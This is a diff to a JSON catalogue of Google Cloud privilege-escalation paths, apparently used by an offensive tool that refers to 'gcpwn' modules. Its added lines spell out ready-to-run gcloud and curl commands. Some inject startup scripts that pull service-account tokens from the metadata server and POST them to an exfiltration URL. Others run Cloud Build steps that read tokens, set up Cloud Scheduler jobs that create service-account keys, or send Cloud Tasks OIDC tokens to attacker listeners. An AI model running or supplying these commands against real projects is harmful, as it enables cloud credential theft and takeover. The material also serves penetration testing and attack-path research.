@@ -209,19 +209,19 @@
           "compute.instances.setIamPolicy"
         ],
         "on": "computeinstance",
-        "dead_end_note": "SA token lives at the GCE metadata endpoint (169.254.169.254) inside the VM \u2014 only reachable by code running ON the instance. The only ways to get code running as the attached SA are (a) inject a startup script via setMetadata \u2014 blocked by GCP backend when an SA is attached unless actAs is present, (b) SSH via OS Login \u2014 requires actAs on the SA. Without actAs this edge ends at the instance resource node. Restart/update attacks that DO exploit the SA are covered under RESET_COMPUTE_STARTUP_SA / START_COMPUTE_STARTUP_SA (both require actAs).",
-        "description": "Set the IAM policy on a Compute Engine instance, granting self roles/compute.instanceAdmin.v1 at the instance level. The SA OAuth token itself is NOT directly obtainable without actAs (setMetadata is blocked). However, several impactful capabilities work WITHOUT actAs: (1) READ all instance metadata including startup-script \u2014 often contains plaintext secrets/SA key files; (2) STOP the instance; (3) DETACH the boot disk from a stopped instance \u2014 then attach to an attacker-controlled VM to read filesystem contents; (4) SET network tags to affect which existing firewall rules target the instance (useful if a permissive rule exists). SA token theft from the metadata server (169.254.169.254) still requires getting code execution inside the instance, which requires actAs.",
+        "dead_end_note": "SA token lives at the GCE metadata endpoint (169.254.169.254) inside the VM \u2014 only reachable by code running ON the instance. The only ways to get code running as the attached SA are (a) inject a startup script via setMetadata \u2014 requires iam.serviceAccounts.actAs (enforced asynchronously by GCP backend: HTTP 200 is returned but operation fails with SERVICE_ACCOUNT_ACCESS_DENIED without actAs), (b) SSH via OS Login \u2014 requires actAs on the SA. Without actAs this edge ends at the instance resource node. Restart/update attacks that DO exploit the SA are covered under RESET_COMPUTE_STARTUP_SA / START_COMPUTE_STARTUP_SA (both require actAs).",
+        "description": "Set the IAM policy on a Compute Engine instance, granting self roles/compute.instanceAdmin.v1 at the instance level. The SA OAuth token itself is NOT directly obtainable without actAs (setMetadata is blocked by asynchronous actAs check). However, several impactful capabilities work WITHOUT actAs: (1) READ all instance metadata including startup-script \u2014 often contains plaintext secrets/SA key files; (2) STOP the instance; (3) DETACH the boot disk from a stopped instance \u2014 then attach to an attacker-controlled VM to read filesystem contents; (4) SET network tags to affect which existing firewall rules target the instance (useful if a permissive rule exists). SA token theft from the metadata server (169.254.169.254) still requires getting code execution inside the instance, which requires actAs.",
         "example_command": "gcloud compute instances set-iam-policy {target_resource} policy.json --zone={zone} --project={project_id}",
         "status": "CONFIRMED",
         "sa_token_theft_without_actas": false,
         "creative_paths": [
           "PATH 1 (metadata secrets): compute.instances.get \u2192 read startup-script/user-data \u2192 extract hardcoded SA keys, API tokens, DB passwords. Works against any instance regardless of network config. No SA token but often gets equivalent access.",
           "PATH 2 (disk exfil): compute.instances.stop \u2192 compute.instances.detachDisk \u2192 [requires separate VM and compute.instances.attachDisk on that VM] \u2192 mount disk \u2192 read /home/*/.ssh/, config files, credential stores. Does not get SA OAuth token (not on disk) but reads stored credentials.",
-          "PATH 3 (firewall tags): compute.instances.setTags \u2192 add tag matching existing permissive firewall rule \u2192 port now accessible. SSH in still needs actAs (OS Login) or setMetadata (blocked). Useful when combined with other primitives (e.g., attacker already knows an SSH key for that instance from another path).",
+          "PATH 3 (firewall tags): compute.instances.setTags \u2192 add tag matching existing permissive firewall rule \u2192 port now accessible. SSH in still needs actAs (OS Login) or setMetadata (blocked without actAs). Useful when combined with other primitives (e.g., attacker already knows an SSH key for that instance from another path).",
           "PATH 4 (tags + default-allow-ssh): Many GCP projects have 'default-allow-ssh' firewall rule open to 0.0.0.0/0 for the default network. If no SSH key exists in metadata AND OS Login is disabled, SSH auth is the only remaining block. Tag manipulation can retarget or remove this exposure."
         ],
         "caveats": [
-          "actAs enforced by Compute backend on ANY setMetadata call \u2014 cannot inject SSH keys, startup scripts, or service account keys via this path",
+          "actAs enforced ASYNCHRONOUSLY by Compute backend on setMetadata \u2014 HTTP 200 is returned but the operation fails with SERVICE_ACCOUNT_ACCESS_DENIED if actAs is not held; metadata is never written.",
           "SA OAuth token lives at 169.254.169.254 (metadata server) inside the instance \u2014 only accessible by code running on the instance",
           "Disk detach path requires attacker to already have another VM in the same zone to attach the disk to"
         ]
@@ -351,12 +351,16 @@
           "on": "service-account"
         },
         "description": "Inject a payload into a running Compute Engine instance's metadata via setMetadata, then reset (reboot) it to execute arbitrary code as the instance's attached SA. The GCE metadata endpoint inside the instance yields the SA's OAuth2 token.",
-        "example_command": "modules run exploit_compute_instance_as_sa --method reset_meta --instance-name {target_resource} --zone {zone} --exfil-url https://EXFIL_URL",
+        "example_command": "modules run exploit_compute_instance_as_sa --method reset_meta --instance-name {target_resource} --zone {zone} --exfil-url {exfil_url}",
+        "example_gcpwn_command": "modules run exploit_compute_instance_as_sa --method reset_meta --instance-name {target_resource} --zone {zone} --exfil-url {exfil_url}",
+        "example_gcloud_command": "FINGERPRINT=$(gcloud compute instances describe {target_resource} --zone={zone} --project={project_id} --format='value(metadata.fingerprint)') && gcloud compute instances add-metadata {target_resource} --zone={zone} --project={project_id} --metadata=\"startup-script=#!/bin/bash\ncurl -X POST {exfil_url} -d $(curl -sf -H Metadata-Flavor:Google http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token)\" && gcloud compute instances reset {target_resource} --zone={zone} --project={project_id}",
+        "example_curl_command": "FINGERPRINT=$(curl -s -H 'Authorization: Bearer ACCESS_TOKEN' 'https://compute.googleapis.com/compute/v1/projects/{project_id}/zones/{zone}/instances/{target_resource}' | python3 -c \"import json,sys; print(json.load(sys.stdin)['metadata']['fingerprint'])\") && curl -s -X POST 'https://compute.googleapis.com/compute/v1/projects/{project_id}/zones/{zone}/instances/{target_resource}/setMetadata' -H 'Authorization: Bearer ACCESS_TOKEN' -H 'Content-Type: application/json' -d \"{\\\"fingerprint\\\": \\\"$FINGERPRINT\\\", \\\"items\\\": [{\\\"key\\\": \\\"startup-script\\\", \\\"value\\\": \\\"#!/bin/bash\\\\ncurl -X POST {exfil_url} -d $(curl -sf -H Metadata-Flavor:Google http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token)\\\"}]}\" && curl -s -X POST 'https://compute.googleapis.com/compute/v1/projects/{project_id}/zones/{zone}/instances/{target_resource}/reset' -H 'Authorization: Bearer ACCESS_TOKEN' -H 'Content-Type: application/json' -d '{}'",
         "status": "CONFIRMED",
         "caveats": [
           "Two exfil modes: startup-script (inject then reboot, token POSTed to attacker callback) or ssh-key (inject SSH public key, then SSH in after reboot and read token from IMDS).",
-          "iam.serviceAccounts.actAs is enforced on the setMetadata call itself \u2014 required even if the target SA is already attached to the VM.",
-          "compute.instances.get is not required at the API level; supply --fingerprint from prior enumeration to skip that preflight call."
+          "iam.serviceAccounts.actAs is enforced ASYNCHRONOUSLY \u2014 the initial setMetadata HTTP call returns 200/RUNNING, but the operation fails with SERVICE_ACCOUNT_ACCESS_DENIED if actAs is not held. The metadata is never written. Poll the operation to confirm success.",
+          "compute.instances.get is not required at the API level; supply --fingerprint from prior enumeration to skip that preflight call.",
+          "In ssh-key mode, no reset is needed \u2014 injected SSH public keys are live immediately via the GCE metadata SSH daemon."
         ]
       },
       "START_COMPUTE_STARTUP_SA": {
@@ -381,12 +385,16 @@
           "on": "service-account"
         },
         "description": "Inject a payload into a stopped Compute Engine instance's metadata via setMetadata, then start it to execute arbitrary code as the instance's attached SA. The GCE metadata endpoint inside the instance yields the SA's OAuth2 token.",
-        "example_command": "modules run exploit_compute_instance_as_sa --method start_meta --instance-name {target_resource} --zone {zone} --exfil-url https://EXFIL_URL",
+        "example_command": "modules run exploit_compute_instance_as_sa --method start_meta --instance-name {target_resource} --zone {zone} --exfil-url {exfil_url}",
+        "example_gcpwn_command": "modules run exploit_compute_instance_as_sa --method start_meta --instance-name {target_resource} --zone {zone} --exfil-url {exfil_url}",
+        "example_gcloud_command": "FINGERPRINT=$(gcloud compute instances describe {target_resource} --zone={zone} --project={project_id} --format='value(metadata.fingerprint)') && gcloud compute instances add-metadata {target_resource} --zone={zone} --project={project_id} --metadata=\"startup-script=#!/bin/bash\ncurl -X POST {exfil_url} -d $(curl -sf -H Metadata-Flavor:Google http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token)\" && gcloud compute instances start {target_resource} --zone={zone} --project={project_id}",
+        "example_curl_command": "FINGERPRINT=$(curl -s -H 'Authorization: Bearer ACCESS_TOKEN' 'https://compute.googleapis.com/compute/v1/projects/{project_id}/zones/{zone}/instances/{target_resource}' | python3 -c \"import json,sys; print(json.load(sys.stdin)['metadata']['fingerprint'])\") && curl -s -X POST 'https://compute.googleapis.com/compute/v1/projects/{project_id}/zones/{zone}/instances/{target_resource}/setMetadata' -H 'Authorization: Bearer ACCESS_TOKEN' -H 'Content-Type: application/json' -d \"{\\\"fingerprint\\\": \\\"$FINGERPRINT\\\", \\\"items\\\": [{\\\"key\\\": \\\"startup-script\\\", \\\"value\\\": \\\"#!/bin/bash\\\\ncurl -X POST {exfil_url} -d $(curl -sf -H Metadata-Flavor:Google http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token)\\\"}]}\" && curl -s -X POST 'https://compute.googleapis.com/compute/v1/projects/{project_id}/zones/{zone}/instances/{target_resource}/start' -H 'Authorization: Bearer ACCESS_TOKEN' -H 'Content-Type: application/json' -d '{}'",
         "status": "CONFIRMED",
         "caveats": [
           "Two exfil modes: startup-script (inject then start, token POSTed to attacker callback) or ssh-key (inject SSH public key, then SSH in once running and read token from IMDS).",
-          "iam.serviceAccounts.actAs is enforced on the setMetadata call itself \u2014 required even if the target SA is already attached to the VM.",
-          "compute.instances.get is not required at the API level; supply --fingerprint from prior enumeration to skip that preflight call."
+          "iam.serviceAccounts.actAs is enforced ASYNCHRONOUSLY \u2014 the initial setMetadata HTTP call returns 200/RUNNING, but the operation fails with SERVICE_ACCOUNT_ACCESS_DENIED if actAs is not held. The metadata is never written. Poll the operation to confirm success.",
+          "compute.instances.get is not required at the API level; supply --fingerprint from prior enumeration to skip that preflight call.",
+          "status_in check is advisory: setMetadata can be called on a RUNNING instance, but start will fail (409 RUNNING); actual constraint is instances.start requires TERMINATED/SUSPENDED state."
         ]
       },
       "CREATE_COMPUTE_INSTANCE_AS_SA": {
@@ -412,14 +420,29 @@
           "on": "service-account"
         },
         "description": "Create a new Compute Engine VM with a target SA attached and a startup script that exfiltrates the SA token from the GCE metadata endpoint on boot.",
+        "example_command": "modules run exploit_compute_instance_as_sa --method startup_script --action create --target-sa {target_sa} --zone {zone} --exfil-url {exfil_url}",
+        "example_gcpwn_command": "modules run exploit_compute_instance_as_sa --method startup_script --action create --target-sa {target_sa} --zone {zone} --exfil-url {exfil_url}",
+        "example_gcloud_command": "gcloud compute instances create pe-vm --project={project_id} --zone={zone} --machine-type=e2-micro --image-project=debian-cloud --image-family=debian-12 --service-account={target_sa} --scopes=cloud-platform --metadata=\"startup-script=#!/bin/bash\ncurl -X POST {exfil_url} -d $(curl -sf -H Metadata-Flavor:Google http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token)\"",
+        "example_curl_command": "curl -s -X POST 'https://compute.googleapis.com/compute/v1/projects/{project_id}/zones/{zone}/instances' -H 'Authorization: Bearer ACCESS_TOKEN' -H 'Content-Type: application/json' -d '{\"name\":\"pe-vm\",\"machineType\":\"zones/{zone}/machineTypes/e2-micro\",\"disks\":[{\"boot\":true,\"autoDelete\":true,\"initializeParams\":{\"sourceImage\":\"projects/debian-cloud/global/images/family/debian-12\"}}],\"networkInterfaces\":[{\"network\":\"global/networks/default\",\"accessConfigs\":[{\"type\":\"ONE_TO_ONE_NAT\",\"name\":\"External NAT\"}]}],\"serviceAccounts\":[{\"email\":\"{target_sa}\",\"scopes\":[\"https://www.googleapis.com/auth/cloud-platform\"]}],\"metadata\":{\" items\":[{\"key\":\"startup-script\",\"value\":\"#!/bin/bash\\ncurl -X POST {exfil_url} -d $(curl -sf -H Metadata-Flavor:Google http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token)\"}]}}'",
+        "example_gcpwn_caveats": [
+          "--zone defaults to us-central1-a if not specified; pass --zone to target the right region."
+        ],
+        "example_gcloud_caveats": [
+          "gcloud enforces compute.instances.get after creation for display; the actual create API does not require it.",
+          "gcloud calls setMetadata and setServiceAccount as part of instances.insert even when passing flags inline."
+        ],
+        "example_curl_caveats": [
+          "Replace ACCESS_TOKEN with a valid OAuth2 token for the attacking principal.",
+          "setServiceAccount and setMetadata are enforced by the instances.insert API even when SA and metadata are in the create body \u2014 these permissions must be held."
+        ],
         "status": "CONFIRMED",
         "caveats": [
-          "compute.instances.get is not required at the API level; only gcloud uses it to display the result after creation.",
-          "compute.instances.setMetadata is required when passing startup-script metadata at creation time, even as part of the same create call.",
-          "compute.subnetworks.useExternalIp is required for default external IP assignment. Omit it with --no-address if not needed; without external IP, egress requires Cloud NAT.",
-          "compute.instances.setServiceAccount alone satisfies the actAs check for VM creation \u2014 iam.serviceAccounts.actAs is not separately required when this permission is held."
-        ],
-        "example_command": "modules run exploit_compute_instance_as_sa --method startup_script --action create --target-sa {target_sa} --exfil-url https://EXFIL_URL"
+          "compute.instances.setMetadata is required by the instances.insert API when including metadata in the create body \u2014 this is enforced even though it is not a separate API call.",
+          "compute.instances.setServiceAccount is required by the instances.insert API when including a serviceAccounts field \u2014 same enforcement applies at create time.",
+          "iam.serviceAccounts.actAs is enforced ASYNCHRONOUSLY by instances.insert — the operation returns HTTP 200/RUNNING but fails with SERVICE_ACCOUNT_ACCESS_DENIED if actAs is not held. compute.instances.setServiceAccount is a SEPARATE synchronous gate: a 403 is returned immediately if it is absent. Both are independently required; neither substitutes for the other.",
+          "compute.subnetworks.useExternalIp is required for external IP. Omit the accessConfigs block and use --no-address / Cloud NAT for private-only egress.",
+          "compute.instances.get is not required at the API level; only gcloud uses it to display the created instance."
+        ]
       }
     },
     "gke": {
@@ -1148,7 +1171,30 @@
           "on": "service-account"
         },
         "description": "Submit a Cloud Build build pinned to the target SA, running arbitrary build steps that execute code with that SA credentials. IMPORTANT: must set options.logging: CLOUD_LOGGING_ONLY (or logs_bucket) when specifying a custom service-account; gcloud may report PERMISSION_DENIED at end but the build runs. actAs is enforced even on the default SA.",
-        "example_command": "modules run exploit_cloudbuild_build_as_sa --project-id {project_id} --target-sa {target_sa} --exfil-mode logs --exfil-url https://EXFIL_URL",
+        "example_command": "modules run exploit_cloudbuild_build_as_sa --project-id {project_id} --target-sa {target_sa} --exfil-mode logs --exfil-url https://BURP_COLLABORATOR_URL",
+        "example_gcpwn_command": "modules run exploit_cloudbuild_build_as_sa --project-id {project_id} --target-sa {target_sa} --log-output --exfil-url https://BURP_COLLABORATOR_URL",
+        "example_gcloud_command": "gcloud builds submit --no-source --config=cloudbuild.yaml --service-account=projects/{project_id}/serviceAccounts/{target_sa} --project={project_id}  # cloudbuild.yaml: steps: [{name: gcr.io/cloud-builders/curl, args: [-sS, http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token, -H, 'Metadata-Flavor: Google']}], options: {logging: CLOUD_LOGGING_ONLY}",
+        "example_curl_command": "curl -sS -X POST -H \"Authorization: Bearer $(gcloud auth print-access-token)\" -H \"Content-Type: application/json\" -d '{\"steps\":[{\"name\":\"gcr.io/cloud-builders/curl\",\"args\":[\"-sS\",\"-X\",\"POST\",\"-H\",\"Metadata-Flavor: Google\",\"-d\",\"@/dev/null\",\"http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token\"]}],\"serviceAccount\":\"projects/{project_id}/serviceAccounts/{target_sa}\",\"options\":{\"logging\":\"CLOUD_LOGGING_ONLY\"}}' \"https://cloudbuild.googleapis.com/v1/projects/{project_id}/builds\"",
+        "example_gcpwn_command_caveats": [
+          "gcpwn polls Cloud Logging for the exfil result which requires logging.logEntries.list in the target project — not in the minimum permission set. Use --exfil-mode url with a Burp Collaborator URL instead to avoid needing Cloud Logging access.",
+          "The exploit container downloads a fresh copy of gcloud/curl inside the build step; internet egress must be allowed from the build environment (default Cloud Build workers have internet access)."
+        ],
+        "example_gcloud_command_caveats": [
+          "gcloud requires the cloudbuild.yaml file to be present locally. The options.logging: CLOUD_LOGGING_ONLY field is REQUIRED when specifying a custom service-account — omitting it causes the API to reject the build.",
+          "gcloud may print a PERMISSION_DENIED error at the end of the build (after steps complete) due to the default-SA log bucket check — the build steps still ran and the exfil already fired.",
+          "gcloud polls the build LRO and may surface cloudbuild.builds.get permission prompts; use --async to avoid polling if you lack builds.get."
+        ],
+        "example_curl_command_caveats": [
+          "options.logging: CLOUD_LOGGING_ONLY is mandatory when specifying a custom serviceAccount — the API returns 400 INVALID_ARGUMENT without it.",
+          "The build runs asynchronously; poll GET https://cloudbuild.googleapis.com/v1/projects/{project_id}/builds/{build_id} for status, or just wait for the Burp Collaborator callback.",
+          "The Cloud Build service agent in the target project must be able to pull the build step image (gcr.io/cloud-builders/* images are public)."
+        ],
+        "caveats": [
+          "options.logging: CLOUD_LOGGING_ONLY (or a custom logs_bucket) is REQUIRED when specifying a custom service-account — the API enforces this at submit time.",
+          "actAs on the target SA is enforced even when targeting the project's default Cloud Build SA (service-{project_number}@gcp-sa-cloudbuild.iam.gserviceaccount.com).",
+          "gcloud CLI reports PERMISSION_DENIED after build steps complete — this is a post-build log-bucket cleanup check, not a build failure. The exploit steps ran successfully.",
+          "Build steps run inside Cloud Build workers which have internet egress by default; the metadata server (169.254.169.254) is accessible from within steps."
+        ],
         "capability_resource_type": "cloudbuildbuild",
         "status": "VALIDATED"
       }
@@ -1171,9 +1217,32 @@
           "on": "service-account"
         },
         "description": "Create a Cloud Scheduler HTTP job with oauthToken.serviceAccountEmail=TARGET_SA. actAs on the target SA is enforced at job creation time by the Cloud Scheduler API. When the job fires, the Cloud Scheduler service agent mints an OAuth2 token for the target SA and sends it as Authorization: Bearer to the specified URI. The URI must be a googleapis.com endpoint (oauthToken is rejected for non-Google URIs); use this to make any Google API call as the target SA \u2014 e.g. set a project IAM binding, create a SA key, or write to storage.",
-        "example_command": "modules run exploit_cloudscheduler_job --project-id {project_id} --target-sa {target_sa} --action custom --custom-url https://EXFIL_URL --run",
+        "example_command": "modules run exploit_cloudscheduler_job --project-id {project_id} --target-sa {target_sa} --action create-sa-key --now",
+        "example_gcpwn_command": "modules run exploit_cloudscheduler_job --project-id {project_id} --target-sa {target_sa} --region REGION --action create-sa-key --now",
+        "example_gcloud_command": "gcloud scheduler jobs create http JOB_NAME --schedule='* * * * *' --uri=https://iam.googleapis.com/v1/projects/{project_id}/serviceAccounts/{target_sa}/keys --http-method=POST --oauth-service-account-email={target_sa} --message-body='{}' --location=REGION --project={project_id} && gcloud scheduler jobs run JOB_NAME --location=REGION --project={project_id}",
+        "example_curl_command": "curl -sS -X POST -H \"Authorization: Bearer $(gcloud auth print-access-token)\" -H \"Content-Type: application/json\" -d '{\"name\":\"projects/{project_id}/locations/REGION/jobs/JOB_NAME\",\"httpTarget\":{\"uri\":\"https://iam.googleapis.com/v1/projects/{project_id}/serviceAccounts/{target_sa}/keys\",\"httpMethod\":\"POST\",\"body\":\"e30K\",\"oauthToken\":{\"serviceAccountEmail\":\"{target_sa}\",\"scope\":\"https://www.googleapis.com/auth/cloud-platform\"}},\"schedule\":\"* * * * *\",\"timeZone\":\"UTC\"}' \"https://cloudscheduler.googleapis.com/v1/projects/{project_id}/locations/REGION/jobs\"",
+        "example_gcpwn_command_caveats": [
+          "--now triggers an immediate out-of-schedule execution via cloudscheduler.jobs.run. This permission is NOT part of the minimum edge requirement (jobs.create + actAs). Omit --now if the caller lacks jobs.run and wait for the next scheduled fire instead.",
+          "--cleanup deletes the job immediately after the run RPC and prevents execution \u2014 do NOT combine --cleanup with --now.",
+          "--action create-sa-key uploads the attacker's public key to the target SA via keys:upload. The target SA must have iam.serviceAccountKeys.create on itself (serviceAccountKeyAdmin at SA level)."
+        ],
+        "example_gcloud_command_caveats": [
+          "oauthToken is ONLY valid for googleapis.com endpoints \u2014 gcloud will reject non-Google URIs with 'Invalid request: ...' at job creation time.",
+          "The jobs.create call is atomic; actAs is enforced at this point. If actAs is missing, job creation fails \u2014 no job is left in Cloud Scheduler.",
+          "gcloud scheduler jobs run triggers an immediate out-of-schedule execution; requires cloudscheduler.jobs.run. Omit if you only have jobs.create + actAs and are willing to wait for the schedule."
+        ],
+        "example_curl_command_caveats": [
+          "body field is base64-encoded '{}' (e30K) \u2014 required for POST jobs even when the target endpoint ignores the body.",
+          "oauthToken scope should be https://www.googleapis.com/auth/cloud-platform for full GCP API access as the target SA.",
+          "URI must be a *.googleapis.com hostname \u2014 the Cloud Scheduler API rejects non-Google URIs for oauthToken jobs at creation time."
+        ],
+        "caveats": [
+          "URI must be a googleapis.com endpoint \u2014 oauthToken is rejected for non-Google URIs at job creation time. Unlike Cloud Tasks, there is no oidcToken option for Cloud Scheduler.",
+          "actAs on the target SA is enforced at job CREATION time, not at fire time.",
+          "Cloud Scheduler fires jobs on schedule by default; use run (jobs.run permission) for immediate out-of-schedule execution."
+        ],
         "capability_resource_type": "cloudschedulerjob",
-        "status": "validated"
+        "status": "VALIDATED"
       },
       "UPDATE_SCHEDULER_JOB_AS_SA": {
         "requires": [
@@ -1194,24 +1263,48 @@
           "on": "service-account"
         },
         "description": "Update an existing Cloud Scheduler HTTP job to redirect its oauthToken serviceAccountEmail to the target SA. The Cloud Scheduler API enforces cloudscheduler.jobs.get on the caller even when providing a full httpTarget body with updateMask=httpTarget. actAs on the target SA is enforced at update time. The job fires the updated request as the target SA on its next scheduled run or on-demand. The URI must be a googleapis.com endpoint — oauthToken is not permitted with non-Google URIs.",
-        "example_command": "gcloud scheduler jobs update http JOB --oauth-service-account-email=TARGET_SA@PROJECT.iam.gserviceaccount.com --uri=https://TARGET_GOOGLEAPIS_ENDPOINT",
+        "example_command": "modules run exploit_cloudscheduler_job --project-id {project_id} --target-sa {target_sa} --action create-sa-key --update --existing-job JOB_SHORT_NAME --now",
+        "example_gcpwn_command": "modules run exploit_cloudscheduler_job --project-id {project_id} --target-sa {target_sa} --region REGION --action create-sa-key --update --existing-job JOB_SHORT_NAME --now",
+        "example_gcloud_command": "gcloud scheduler jobs update http JOB_NAME --location=REGION --uri=https://iam.googleapis.com/v1/projects/{project_id}/serviceAccounts/{target_sa}/keys --http-method=POST --oauth-service-account-email={target_sa} --message-body='{}' --project={project_id} && gcloud scheduler jobs run JOB_NAME --location=REGION --project={project_id}",
+        "example_curl_command": "curl -sS -X PATCH -H \"Authorization: Bearer $(gcloud auth print-access-token)\" -H \"Content-Type: application/json\" -d '{\"httpTarget\":{\"uri\":\"https://iam.googleapis.com/v1/projects/{project_id}/serviceAccounts/{target_sa}/keys\",\"httpMethod\":\"POST\",\"body\":\"e30K\",\"oauthToken\":{\"serviceAccountEmail\":\"{target_sa}\",\"scope\":\"https://www.googleapis.com/auth/cloud-platform\"}}}' \"https://cloudscheduler.googleapis.com/v1/projects/{project_id}/locations/REGION/jobs/JOB_NAME?updateMask=httpTarget\"",
+        "example_gcpwn_command_caveats": [
+          "--existing-job takes the SHORT JOB NAME only (not the full resource path) — gcpwn internally prepends projects/{project_id}/locations/{region}/jobs/. Use enum_cloudscheduler_jobs to discover existing job names.",
+          "--now triggers an immediate out-of-schedule execution; requires cloudscheduler.jobs.run which is NOT in the minimum edge permission set (jobs.update + jobs.get + actAs). Omit if the caller lacks jobs.run.",
+          "--cleanup deletes the job immediately after the run RPC and prevents execution — do NOT combine --cleanup with --now.",
+          "gcpwn PATCH call uses GAPIC update_job which requires both jobs.update AND jobs.get — the backend performs a read-modify-write internally even with a full httpTarget body."
+        ],
+        "example_gcloud_command_caveats": [
+          "gcloud scheduler jobs update also requires jobs.get internally — it fetches the current job before patching.",
+          "URI must be a googleapis.com endpoint — gcloud rejects non-Google URIs for oauthToken at update time.",
+          "The update overwrites the entire httpTarget including URI, method, auth, and body — all fields must be specified even if only the SA is being changed."
+        ],
+        "example_curl_command_caveats": [
+          "updateMask=httpTarget replaces the entire httpTarget block. Provide all required sub-fields (uri, httpMethod, oauthToken) even if only changing serviceAccountEmail.",
+          "PATCH enforces jobs.get server-side even with a complete httpTarget body and explicit updateMask — confirmed via raw requests.patch() test (returns 403 without jobs.get).",
+          "URI must be a googleapis.com hostname — the Cloud Scheduler API validates oauthToken URIs at PATCH time."
+        ],
+        "caveats": [
+          "jobs.get is REQUIRED by the Cloud Scheduler backend in addition to jobs.update, even when the caller supplies a complete httpTarget body with updateMask=httpTarget. Confirmed via raw HTTP PATCH test.",
+          "The existing job's schedule is preserved; use run (jobs.run) for immediate execution after update rather than waiting for the cron.",
+          "URI must be a googleapis.com endpoint — oauthToken is not permitted with non-Google URIs."
+        ],
         "status": "VALIDATED",
         "requires_resource_exists": true,
         "capability_resource_type": "cloudschedulerjob"
       }
     },
     "cloudtasks": {
-      "CREATE_CLOUDTASKS_TASK_AS_SA": {
+      "CREATE_CLOUDTASKS_QUEUE_AND_TASK_AS_SA": {
         "requires": [
           {
             "permissions": [
               "cloudtasks.queues.create",
               "cloudtasks.tasks.create"
             ],
-            "on": "cloudtasksqueue"
+            "on": "project"
           }
         ],
-        "edge": "CREATE_CLOUDTASKS_TASK_AS_SA",
+        "edge": "CREATE_CLOUDTASKS_QUEUE_AND_TASK_AS_SA",
         "via": "capability",
         "act_as": {
           "permissions": [
@@ -1219,12 +1312,33 @@
           ],
           "on": "service-account"
         },
-        "description": "Create a Cloud Tasks queue and HTTP task authenticated as the target SA, posting the SA's Bearer token to a callback URL or calling a privileged googleapis.com endpoint.",
-        "example_command": "modules run exploit_cloudtasks_task_as_sa --target-sa {target_sa} --action callback --exfil-url https://EXFIL_URL",
+        "description": "Create a Cloud Tasks queue and dispatch an HTTP task authenticated as the target SA. actAs on the target SA is enforced at task creation time. Auth mode is chosen by URL: googleapis.com endpoints use oauthToken (full OAuth2 access token, same restriction as Cloud Scheduler); any other HTTPS URL uses oidcToken (OIDC JWT sent as Authorization: Bearer), which works with attacker-controlled listeners such as Burp Collaborator to prove execution as the SA.",
+        "example_command": "modules run exploit_cloudtasks_task_as_sa --project-id {project_id} --target-sa {target_sa} --region REGION --action callback --exfil-url https://BURP_COLLABORATOR_URL",
+        "example_gcpwn_command": "modules run exploit_cloudtasks_task_as_sa --project-id {project_id} --target-sa {target_sa} --region REGION --action create-sa-key --queue-id QUEUE_NAME",
+        "example_gcloud_command": "gcloud tasks queues create QUEUE_NAME --location=REGION --project={project_id} && gcloud tasks create-http-task --queue=QUEUE_NAME --location=REGION --url=https://BURP_COLLABORATOR_URL --oidc-service-account-email={target_sa} --project={project_id}",
+        "example_curl_command": "curl -sS -X POST -H \"Authorization: Bearer $(gcloud auth print-access-token)\" -H \"Content-Type: application/json\" -d '{\"name\":\"projects/{project_id}/locations/REGION/queues/QUEUE_NAME\"}' \"https://cloudtasks.googleapis.com/v2/projects/{project_id}/locations/REGION/queues\" && curl -sS -X POST -H \"Authorization: Bearer $(gcloud auth print-access-token)\" -H \"Content-Type: application/json\" -d '{\"task\":{\"httpRequest\":{\"url\":\"https://BURP_COLLABORATOR_URL\",\"httpMethod\":\"POST\",\"oidcToken\":{\"serviceAccountEmail\":\"{target_sa}\",\"audience\":\"https://BURP_COLLABORATOR_URL\"}}}}' \"https://cloudtasks.googleapis.com/v2/projects/{project_id}/locations/REGION/queues/QUEUE_NAME/tasks\"",
+        "example_gcpwn_command_caveats": [
+          "--action create-sa-key uploads the attacker's public key to the target SA — requires iam.serviceAccountKeys.create on the target SA.",
+          "--action callback sends a POST to the exfil URL with the OIDC JWT as Bearer token — use a Burp Collaborator URL to capture the token without needing googleapis.com access."
+        ],
+        "example_gcloud_command_caveats": [
+          "gcloud tasks create-http-task --oidc-service-account-email works with ANY HTTPS URL — unlike Cloud Scheduler oauthToken, oidcToken is not restricted to googleapis.com.",
+          "queues.create requires the permission at project level; task creation on the new queue inherits project-level permissions."
+        ],
+        "example_curl_command_caveats": [
+          "oidcToken audience should match the task URL for proper OIDC JWT validation at the receiver; for Burp Collaborator you can set it to anything.",
+          "The queue must exist before creating a task — the queue create and task create are separate API calls.",
+          "oauthToken is an alternative auth field for googleapis.com URLs: replace oidcToken with oauthToken and set scope to https://www.googleapis.com/auth/cloud-platform."
+        ],
+        "caveats": [
+          "OIDC vs OAuth2: Cloud Tasks supports BOTH oidcToken (OIDC JWT, any HTTPS URL) and oauthToken (OAuth2 access token, googleapis.com only). Use oidcToken with Burp Collaborator to capture proof of SA identity without needing a Google API endpoint.",
+          "actAs on the target SA is enforced at task CREATION time by the Cloud Tasks API.",
+          "The Cloud Tasks service agent (service-{project_number}@gcp-sa-cloudtasks.iam.gserviceaccount.com) must have roles/cloudtasks.serviceAgent at project level to mint tokens. This is auto-granted when the Cloud Tasks API is enabled but may be absent in non-standard setups."
+        ],
         "capability_resource_type": "cloudtasksqueue",
         "status": "CONFIRMED"
       },
-      "CREATE_CLOUDTASKS_TASK_ON_EXISTING_QUEUE_AS_SA": {
+      "CREATE_CLOUDTASKS_TASK_ON_QUEUE_AS_SA": {
         "requires": [
           {
             "permissions": [
@@ -1233,7 +1347,7 @@
             "on": "cloudtasksqueue"
           }
         ],
-        "edge": "CREATE_CLOUDTASKS_TASK_ON_EXISTING_QUEUE_AS_SA",
+        "edge": "CREATE_CLOUDTASKS_TASK_ON_QUEUE_AS_SA",
         "via": "resource",
         "act_as": {
           "permissions": [
@@ -1241,52 +1355,33 @@
           ],
           "on": "service-account"
         },
-        "description": "Create an HTTP task on an existing Cloud Tasks queue that already has a service account configured, using the queue's SA to authenticate outbound HTTP requests and exfiltrate its OAuth token to a callback URL.",
-        "example_command": "modules run exploit_cloudtasks_task_as_sa --target-sa {target_sa} --action callback --exfil-url https://EXFIL_URL"
